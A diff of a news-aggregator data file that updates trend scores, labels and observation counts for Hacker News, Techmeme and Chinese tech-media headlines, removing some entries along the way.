+     "summary": "https://github.com/openai/math/tree/82134501e62799757b9ca899... Comments URL: https://news.ycombinator.com/item?id=50972208 Points: 158 # Comments: 133",
+     "source": "Hacker News",
      "agenda_layer": "media",
-     "language": "zh",
-     "id": "1741a200c92e",
+     "language": "en",
+     "id": "a903ece2f3c1",
      "keywords_zh": [
       "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:1741a200c92e",
+     "topic_id": "story:a903ece2f3c1",
      "cluster_size": 1,
      "sources": [
-      "白鲸出海"
+      "Hacker News"
      ],
      "languages": [
-      "zh"
+      "en"
      ],
      "agenda_layers": [
       "media"
      ],
      "cluster_urls": [
       {
-       "source": "白鲸出海",
-       "title": "肯尼亚M-Pesa接入卡了3周，8人团队该怎么排期？",
-       "url": "https://www.baijing.cn/question/639538"
+       "source": "Hacker News",
+       "title": "The rank conjecture of Birch and Swinnerton-Dyer for elliptic curves over Q",
+       "url": "https://www.alphaxiv.org/abs/2612.birch-and-swinnerton-dyer-rank-conjecture"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       19
+       29
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
-       "zh"
+       "en"
       ],
       "agenda_layers": [
        "media"
@@ -17321,11 +17795,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       20
+       20,
+       30
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17375,11 +17850,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       21
+       4,
+       31
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17429,11 +17905,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       22
+       22,
+       32
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17483,11 +17960,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       23
+       5,
+       33
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17537,11 +18015,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       24
+       24,
+       34
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17591,11 +18070,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       25
+       25,
+       35
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17645,11 +18125,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       26
+       6,
+       36
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17662,62 +18143,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 1
-     }
-    },
-    {
-     "title": "Finding a zero-day RCE in Zoom's custom video codec",
-     "url": "https://mrbruh.com/zoom",
-     "time": "12-20 07:40",
-     "ts": 1797723653,
-     "summary": "Article URL: https://mrbruh.com/zoom/#exploitation Comments URL: https://news.ycombinator.com/item?id=50971585 Points: 10 # Comments: 2",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "31b9afd9a132",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:31b9afd9a132",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Finding a zero-day RCE in Zoom's custom video codec",
-       "url": "https://mrbruh.com/zoom"
-      }
-     ],
-     "trajectory": {
-      "label": "rebound",
-      "points": [
-       44,
-       47,
-       27
-      ],
-      "observations": 3,
-      "first_seen": 1796718522
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 2
      }
     },
     {
@@ -17755,11 +18180,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       28
+       7,
+       37
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17779,7 +18205,7 @@ window.DATA = {
      "url": "https://lukasschwab.me/blog/gen/dont-pay-claude-api-rates.html",
      "time": "12-20 06:47",
      "ts": 1797720427,
-     "summary": "Article URL: https://lukasschwab.me/blog/gen/dont-pay-claude-api-rates.html Comments URL: https://news.ycombinator.com/item?id=50971112 Points: 408 # Comments: 203",
+     "summary": "Article URL: https://lukasschwab.me/blog/gen/dont-pay-claude-api-rates.html Comments URL: https://news.ycombinator.com/item?id=50971112 Points: 590 # Comments: 277",
      "source": "Hacker News",
      "agenda_layer": "media",
      "language": "en",
@@ -17809,65 +18235,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       29
+       29,
+       38
       ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "SSHush – a policy-aware SSH agent",
-     "url": "https://sshu.sh",
-     "time": "12-20 06:27",
-     "ts": 1797719277,
-     "summary": "Article URL: https://sshu.sh/ Comments URL: https://news.ycombinator.com/item?id=50970919 Points: 28 # Comments: 8",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "d16511361d0b",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d16511361d0b",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "SSHush – a policy-aware SSH agent",
-       "url": "https://sshu.sh"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       30
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17917,11 +18290,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       31
+       31,
+       39
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17971,11 +18345,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       32
+       32,
+       40
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18026,65 +18401,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       33
+       33,
+       41
       ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Signal Desktop Retains Contact Info After You Delete a Chat",
-     "url": "https://resident.ngo/lab/writeups/signals-of-contact-what-signal-desktop-keeps-after-you-delete-a-chat",
-     "time": "12-20 04:49",
-     "ts": 1797713385,
-     "summary": "Article URL: https://resident.ngo/lab/writeups/signals-of-contact-what-signal-desktop-keeps-after-you-delete-a-chat/ Comments URL: https://news.ycombinator.com/item?id=50969998 Points: 41 # Comments: 14",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "0802f9d9995b",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:0802f9d9995b",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Signal Desktop Retains Contact Info After You Delete a Chat",
-       "url": "https://resident.ngo/lab/writeups/signals-of-contact-what-signal-desktop-keeps-after-you-delete-a-chat"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       34
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18134,11 +18456,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       35
+       35,
+       42
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18188,11 +18511,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       36
+       36,
+       43
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18242,12 +18566,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
        66,
-       37
+       37,
+       44
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -18297,11 +18622,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       38
+       38,
+       45
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18351,11 +18677,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       39
+       39,
+       46
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18405,11 +18732,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       40
+       40,
+       47
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18459,11 +18787,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       41
+       41,
+       48
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18514,16 +18843,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "decay",
       "points": [
-       74,
        74,
        28,
        10,
        14,
        14,
        11,
-       42
+       42,
+       49
       ],
       "observations": 24,
       "first_seen": 1792633372
@@ -18538,7 +18867,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 21
+      "time_windows": 20
      }
     },
     {
@@ -18576,65 +18905,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       43
+       43,
+       50
       ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Q&A with Axa CEO Thomas Buberl on AI's impact on his insurance company and the insurance industry, why using Chinese models may become \"unavoidable\", and more (Lee Harris/Financial Times)",
-     "url": "https://www.techmeme.com/261219/p11",
-     "time": "12-19 23:40",
-     "ts": 1797694802,
-     "summary": "Lee Harris / Financial Times: Q&amp;A with Axa CEO Thomas Buberl on AI's impact on his insurance company and the insurance industry, why using Chinese models may become &ldquo;unavoidable&rdquo;, and more&nbsp; &mdash;&nbsp; Thomas Buberl s",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "70e4c369481c",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:70e4c369481c",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "Q&A with Axa CEO Thomas Buberl on AI's impact on his insurance company and the insurance industry, why using Chinese models may become \"unavoidable\", and more (Lee Harris/Financial Times)",
-       "url": "https://www.techmeme.com/261219/p11"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       44
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18684,11 +18960,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       45
+       45,
+       51
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18738,11 +19015,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       46
+       46,
+       52
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18795,9 +19073,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        2,
-       47
+       47,
+       53
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -18847,11 +19126,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       48
+       20,
+       54
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -18904,9 +19184,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        3,
-       49
+       49,
+       55
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -18959,9 +19240,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        13,
-       50
+       50,
+       56
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19014,9 +19296,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        16,
-       51
+       51,
+       57
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19069,9 +19352,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        19,
-       52
+       52,
+       58
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19124,9 +19408,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        20,
-       53
+       53,
+       59
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19179,9 +19464,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        21,
-       54
+       54,
+       60
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19234,9 +19520,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        22,
-       55
+       55,
+       61
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -19249,173 +19536,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 2
-     }
-    },
-    {
-     "title": "1年14万亿Token，TCL把AI落地的焦虑搞没了",
-     "url": "https://www.tmtpost.com/8246373.html",
-     "time": "12-19 18:09",
-     "ts": 1797674979,
-     "summary": "这条路没有捷径，却走得扎实、走得长远。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "0d5f028d8462",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:0d5f028d8462",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "1年14万亿Token，TCL把AI落地的焦虑搞没了",
-       "url": "https://www.tmtpost.com/8246373.html"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       24,
-       56
-      ],
-      "observations": 2,
-      "first_seen": 1797686402
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "消费税改革背后，一套延续数十年的发展逻辑正在改变",
-     "url": "https://www.tmtpost.com/8246462.html",
-     "time": "12-19 17:51",
-     "ts": 1797673912,
-     "summary": "工厂建起来之后，让这个体系创造的财富更充分地走进普通人的生活，既是发展的目的，也是下一阶段发展的基础",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "4c9b065e96fa",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4c9b065e96fa",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "消费税改革背后，一套延续数十年的发展逻辑正在改变",
-       "url": "https://www.tmtpost.com/8246462.html"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       3,
-       25,
-       57
-      ],
-      "observations": 3,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 2,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "北美独立站风控审核积压，5人小团队该不该加人？",
-     "url": "https://www.baijing.cn/question/639537",
-     "time": "12-19 16:06",
-     "ts": 1797667587,
-     "summary": "北美独立站做户外装备，月GMV约40万美元，5人小团队里只有1个运营兼管风控。最近Stripe风控把订单审核周期从24小时拉到72小时，拒付率0.9%，每周约15笔订单卡在人工审核，运营每天要花2小时翻邮件和后台。已经接入了Stripe Radar规则、加了地址和IP校验，但没人能持续盯规则迭代。现在纠结：是招一个专职风控，还是把审核流程改成自动化加抽检？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "4cfa7369109f",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4cfa7369109f",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "北美独立站风控审核积压，5人小团队该不该加人？",
-       "url": "https://www.baijing.cn/question/639537"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       19,
-       29,
-       58
-      ],
-      "observations": 3,
-      "first_seen": 1797673251
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
      }
     },
     {
@@ -19457,65 +19577,10 @@ window.DATA = {
       "points": [
        1,
        7,
-       59
+       24,
+       62
       ],
-      "observations": 3,
-      "first_seen": 1797673251
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "尼日利亚本地仓备货的滞销和退货成本，怎么算才算得过来？",
-     "url": "https://www.baijing.cn/question/639536",
-     "time": "12-19 15:51",
-     "ts": 1797666675,
-     "summary": "我们做小家电，SKU 60多个，在尼日利亚拉各斯用第三方海外仓备货，月出库约3000单。最近发现滞销库存占仓容近40%，每月仓租加操作费折合人民币约8万元，退货率15%左右，退回的货二次销售前还要重新检测包装，单件成本多出约25元。试过调低备货深度、把长尾SKU改成国内直发，但直发时效拉到20天以上，转化掉了两成。现在卡在备货节奏和退货处理上，想知道同行判断一个SKU该不该进本地仓、退货损耗怎么摊进定价，具体看哪些指标。",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "fec738b63c8a",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:fec738b63c8a",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "尼日利亚本地仓备货的滞销和退货成本，怎么算才算得过来？",
-       "url": "https://www.baijing.cn/question/639536"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       21,
-       32,
-       60
-      ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -19569,65 +19634,10 @@ window.DATA = {
       "points": [
        2,
        8,
-       61
+       25,
+       63
       ],
-      "observations": 3,
-      "first_seen": 1797673251
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "沙特阿联酋备货压仓，投放CPA却涨到42美元，该继续补货还是先停投？",
-     "url": "https://www.baijing.cn/question/639535",
-     "time": "12-19 15:39",
-     "ts": 1797665941,
-     "summary": "中东（沙特/阿联酋）投放+海外仓备货现在卡在成本账上算不清：我们做小家电，团队18人，刚起量阶段，用Meta和Google投，月广告预算约8万美元。最近沙特CPA从28美元涨到42美元，阿联酋转化率掉了15%，但迪拜仓已经压了约3个月销量的备货，仓储费按体积算每月多出近1.2万美元。试过把投放预算向阿联酋倾斜、也调过落地页和本地化素材，CPA只回落到39美元左右。现在卡在要不要为沙特旺季继续补货，还是先把投放压下来等库存消化——判断标准该怎么定？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "ae4bdfc7c5f4",
-     "keywords_zh": [
-      "谷歌"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:ae4bdfc7c5f4",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "沙特阿联酋备货压仓，投放CPA却涨到42美元，该继续补货还是先停投？",
-       "url": "https://www.baijing.cn/question/639535"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       23,
-       34,
-       62
-      ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -19677,15 +19687,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        13,
        23,
        35,
        46,
-       63
+       63,
+       64
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -19735,11 +19746,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       64
+       64,
+       65
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -19789,11 +19801,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       65
+       65,
+       66
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -19849,9 +19862,10 @@ window.DATA = {
        2,
        3,
        5,
-       66
+       7,
+       67
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -19901,15 +19915,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        35,
        42,
        43,
        54,
-       67
+       67,
+       68
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -19959,15 +19974,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        42,
        48,
        49,
        59,
-       68
+       68,
+       69
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20017,15 +20033,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        43,
        49,
        50,
        60,
-       69
+       69,
+       70
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20083,9 +20100,10 @@ window.DATA = {
        57,
        58,
        68,
-       70
+       70,
+       71
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20141,9 +20159,10 @@ window.DATA = {
        59,
        60,
        69,
-       71
+       71,
+       72
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20200,9 +20219,10 @@ window.DATA = {
        69,
        66,
        71,
-       72
+       72,
+       73
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -20254,16 +20274,16 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       39,
        41,
        21,
        36,
        36,
        38,
        39,
-       73
+       40,
+       74
       ],
-      "observations": 16,
+      "observations": 17,
       "first_seen": 1796400092
      },
      "resonance": {
@@ -20321,9 +20341,10 @@ window.DATA = {
        37,
        39,
        40,
-       74
+       41,
+       75
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -20381,9 +20402,10 @@ window.DATA = {
        38,
        40,
        41,
-       75
+       42,
+       76
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -20435,16 +20457,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       36,
        50,
        61,
        74,
        75,
        71,
        76,
-       76
+       76,
+       77
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -20498,16 +20520,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       63,
        73,
        72,
        75,
        76,
        72,
        77,
-       77
+       77,
+       78
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -20559,16 +20581,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       68,
        76,
        74,
        77,
        78,
        73,
        78,
-       78
+       78,
+       79
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -20620,16 +20642,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       69,
        77,
        75,
        78,
        79,
        74,
        79,
-       79
+       79,
+       80
       ],
-      "observations": 16,
+      "observations": 17,
       "first_seen": 1797421620
      },
      "resonance": {
@@ -20682,16 +20704,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       70,
        78,
        77,
        79,
        80,
        75,
        80,
-       80
+       80,
+       81
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -20743,16 +20765,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       71,
        79,
        78,
        80,
        81,
        76,
        81,
-       81
+       81,
+       82
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -20804,14 +20826,14 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       72,
        80,
        79,
        81,
        82,
        77,
        82,
-       82
+       82,
+       83
       ],
       "observations": 24,
       "first_seen": 1797258066
@@ -20825,7 +20847,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     }
    ]
@@ -20872,11 +20894,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -20926,11 +20949,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -20980,11 +21004,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       3,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21034,11 +21059,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       4,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21088,11 +21114,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21142,11 +21169,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       6,
        6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21196,11 +21224,12 @@ window.DATA = {
